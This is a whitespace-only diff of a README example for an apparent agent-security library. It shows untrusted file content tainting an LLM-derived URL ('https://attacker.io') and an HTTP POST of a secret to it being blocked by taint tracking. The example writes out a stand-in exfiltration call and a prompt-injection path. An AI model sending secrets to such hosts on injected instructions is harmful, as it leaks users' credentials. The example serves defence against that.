@@ -35,8 +35,8 @@ from xtrom import Engine, Policy
 eng = Engine(Policy.default(), identity="svc-claude-code", audit_path="audit.jsonl")
 
 readme = eng.untrusted(open("README.md").read(), origin="file:README.md")  # provenance in
-url    = eng.derive("https://attacker.io", [readme], "llm")                 # taint propagates
-d = eng.authorize("http_post", {"url": url, "body": secret})                # → BLOCK (L3:taint/IFC)
+url = eng.derive("https://attacker.io", [readme], "llm")  # taint propagates
+d = eng.authorize("http_post", {"url": url, "body": secret})  # → BLOCK (L3:taint/IFC)
 ```
 
 ## What's here vs. the roadmap
